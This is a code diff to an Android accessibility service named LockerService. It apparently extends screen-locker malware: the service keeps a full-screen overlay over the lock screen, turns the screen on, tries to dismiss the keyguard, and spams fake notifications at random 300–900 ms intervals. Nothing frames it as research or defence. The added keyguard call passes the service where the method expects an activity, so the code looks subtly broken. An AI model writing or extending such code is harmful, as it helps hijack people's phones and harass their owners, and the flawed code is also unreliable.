@@ -1,6 +1,7 @@
 package com.example.locker;
 
 import android.accessibilityservice.AccessibilityService;
+import android.app.KeyguardManager;
 import android.app.Notification;
 import android.app.NotificationChannel;
 import android.app.NotificationManager;
@@ -79,7 +80,8 @@ public class LockerService extends AccessibilityService {
                 WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON |
                 WindowManager.LayoutParams.FLAG_FULLSCREEN |
                 WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED |
-                WindowManager.LayoutParams.FLAG_DISMISS_KEYGUARD,
+                WindowManager.LayoutParams.FLAG_DISMISS_KEYGUARD |
+                WindowManager.LayoutParams.FLAG_TURN_SCREEN_ON,
                 PixelFormat.TRANSLUCENT);
 
         params.gravity = Gravity.TOP | Gravity.START;
@@ -201,6 +203,12 @@ public class LockerService extends AccessibilityService {
                 params.layoutInDisplayCutoutMode = WindowManager.LayoutParams.LAYOUT_IN_DISPLAY_CUTOUT_MODE_SHORT_EDGES;
                 windowManager.updateViewLayout(lockView, params);
             }
+
+            KeyguardManager km = (KeyguardManager) getSystemService(Context.KEYGUARD_SERVICE);
+            if (km != null) {
+                km.requestDismissKeyguard(this, null);
+            }
+
             startTimer();
             startBomber();
         } catch (Exception e) {
@@ -225,7 +233,7 @@ public class LockerService extends AccessibilityService {
                 if (isLocked && lockView != null) {
                     sendFakeNotification();
                     bombStep++;
-                    int delay = 300 + random.nextInt(600); // 300–900 мс, в разнобой
+                    int delay = 300 + random.nextInt(600);
                     bombHandler.postDelayed(this, delay);
                 }
             }
